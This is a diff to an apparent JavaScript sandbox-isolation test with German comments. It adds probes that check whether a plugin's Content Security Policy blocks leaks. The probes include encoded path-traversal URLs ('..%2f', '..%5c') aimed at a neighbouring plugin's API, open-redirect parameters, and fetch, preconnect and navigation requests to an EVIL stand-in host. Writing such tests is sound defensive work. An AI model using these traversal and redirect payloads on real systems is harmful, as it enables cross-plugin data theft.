@@ -87,6 +87,26 @@ const PROBES = {
       return 'versucht';
     },
   },
+  // Bestehen die CSP, weil der Browser den Pfad unverändert vergleicht; erst ein Server, der dekodiert, landet beim Nachbarn
+  kodiert: {
+    schraegstrich: async () => (await fetch(`${base}/1.0.0/..%2f..%2fandere/api/leck-kodiert-a`)).status,
+    rueckstrich: async () => (await fetch(`${base}/1.0.0/..%5c..%5candere/api/leck-kodiert-b`)).status,
+    doppelt: async () => (await fetch(`${base}/1.0.0//leck-kodiert-c`)).status,
+  },
+  umleitung: {
+    nachbar: async () => (await fetch(`${base}/api/x?umleitung=/plugins/andere/api/leck-umleitung`)).status,
+    // ohne CORS, sonst scheitert schon die Umleitung an `*` mit Zugangsdaten
+    api: async () => (await fetch(`${base}/api/x?umleitung=/api/leck-umleitung`, { credentials: 'include', mode: 'no-cors' })).type,
+    fremd: async () => (await fetch(`${base}/api/x?umleitung=${EVIL}/leck-umleitung`)).status,
+  },
+  fremderHost: { fetch: async () => (await fetch(`${EVIL}/leck-freigabe`)).status },
+  vorverbinden: {
+    preconnect: async () => {
+      document.head.append(Object.assign(document.createElement('link'), { rel: 'preconnect', href: EVIL }));
+      await wait(1500);
+      return 'versucht';
+    },
+  },
   // Danach ist das Dokument weg, deshalb je für sich
   navigation: { selbst: () => ((location.href = `${EVIL}/leck-navigation`), 'versucht') },
   nachbar: { dienst: () => ((location.href = '/plugins/andere/api/leck-navigation'), 'versucht') },
